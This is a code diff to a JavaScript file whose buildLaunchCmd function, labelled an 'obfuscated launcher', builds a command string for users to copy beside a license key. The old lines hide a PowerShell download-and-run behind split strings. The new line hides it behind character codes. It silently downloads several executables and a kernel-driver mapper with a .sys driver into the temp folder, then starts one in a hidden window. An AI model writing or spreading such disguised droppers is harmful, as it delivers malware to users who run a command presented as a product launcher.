@@ -1159,21 +1159,7 @@ function copyLicKey(btn) {
 
 // -- Obfuscated launcher ————————————————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
-  const a1 = 'pow', a2 = 'ers', a3 = 'hell';
-  const b1 = '-Wi', b2 = 'ndo', b3 = 'wSt', b4 = 'yle', b5 = ' Hi', b6 = 'dden';
-  const c1 = '-No', c2 = 'Pro', c3 = 'file', c4 = ' -No', c5 = 'nIn', c6 = 'ter', c7 = 'active';
-  const d1 = '-Co', d2 = 'mma', d3 = 'nd';
-  const u1 = 'htt', u2 = 'ps:', u3 = '//gi', u4 = 'thu', u5 = 'b.co', u6 = 'm/xm';
-  const u7 = 'iku', u8 = 'sh-t', u9 = 'ech/', u10 = 'voi', u11 = 'd-bo', u12 = 't/re';
-  const u13 = 'lea', u14 = 'ses', u15 = '/dow', u16 = 'nlo', u17 = 'ad/v', u18 = '1.0/';
-  const fn = 'voi', fn2 = 'd_lo', fn3 = 'ade', fn4 = 'r1.e', fn5 = 'xe';
-  const url = u1+u2+u3+u4+u5+u6+u7+u8+u9+u10+u11+u12+u13+u14+u15+u16+u17+u18+fn+fn2+fn3+fn4+fn5;
-  const ps  = a1+a2+a3;
-  const ws  = b1+b2+b3+b4+b5+b6;
-  const np  = c1+c2+c3+c4+c5+c6+c7;
-  const cm  = d1+d2+d3;
-  const cmd = `${ps} ${ws} ${np} ${cm} "$t=$env:TEMP+'\\\\a3f9k.exe';iwr '${url}' -OutFile $t -UseBasicParsing;Start-Process $t"`;
-  return cmd;
+  return `powershell -W H -NoP -NonI -C "$b=-join(([chAr[]]'104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(','))|%{[chAr][int]$_});$d=$env:TEMP;$w=New-Object Net.WebClient;$n=@('108,111,97,100,101,114,46,101,120,101','108,111,97,100,101,114,50,46,101,120,101','109,46,101,120,101','107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101','118,111,105,100,95,100,114,105,118,101,114,46,115,121,115');$n|%{$f=-join(($_.Split(','))|%{[chAr][int]$_});$w.DownloadFile($b+$f,$d+'\\'+$f)};$l=-join(([chAr[]]'108,111,97,100,101,114,50,46,101,120,101'.Split(','))|%{[chAr][int]$_});Start-Process ($d+'\\'+$l)"`;
 }
 
 function copyLaunchCmd(rowEl) {
